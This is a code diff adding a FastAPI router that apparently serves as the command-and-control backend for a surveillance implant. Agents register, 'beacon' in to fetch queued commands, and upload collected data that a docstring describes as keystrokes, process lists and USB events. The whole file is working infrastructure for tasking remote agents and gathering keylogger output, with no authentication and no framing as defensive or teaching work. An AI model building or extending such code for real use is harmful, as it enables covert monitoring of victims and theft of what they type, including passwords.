@@ -1,0 +1,49 @@
+from fastapi import APIRouter, Depends, HTTPException
+from sqlalchemy.orm import Session
+from sqlalchemy.sql import func
+import models, schemas
+from database import get_db
+
+# This sets up the prefix so all routes here start with /api/agent
+router = APIRouter(prefix="/api/agent", tags=["Agent Operations"])
+
+@router.post("/register", response_model=schemas.AgentResponse)
+def register_agent(agent_data: schemas.AgentRegister, db: Session = Depends(get_db)):
+    """Agent calls this once on startup to get an ID."""
+    db_agent = models.Agent(**agent_data.model_dump())
+    db.add(db_agent)
+    db.commit()
+    db.refresh(db_agent)
+    return db_agent
+
+@router.post("/beacon/{agent_id}", response_model=list[schemas.CommandResponse])
+def agent_beacon(agent_id: int, db: Session = Depends(get_db)):
+    """The heartbeat. Agent calls this every X seconds to show it's online and fetch commands."""
+    # 1. Verify agent exists
+    agent = db.query(models.Agent).filter(models.Agent.id == agent_id).first()
+    if not agent:
+        raise HTTPException(status_code=404, detail="Agent not found. Register first.")
+    
+    # 2. Update the 'last_seen' timestamp to right now
+    agent.last_seen = func.now()
+    
+    # 3. Fetch any commands waiting for this agent
+    commands = db.query(models.Command).filter(
+        models.Command.agent_id == agent_id, 
+        models.Command.status == "Pending"
+    ).all()
+
+    # 4. Mark them as sent so we don't send them again next beacon
+    for cmd in commands:
+        cmd.status = "Sent"
+
+    db.commit()
+    return commands
+
+@router.post("/upload/logs/{agent_id}")
+def upload_logs(agent_id: int, log_data: schemas.LogCreate, db: Session = Depends(get_db)):
+    """Agent dumps keystrokes, process lists, or USB events here."""
+    db_log = models.Log(agent_id=agent_id, **log_data.model_dump())
+    db.add(db_log)
+    db.commit()
+    return {"status": "success", "message": "Logs secured."}
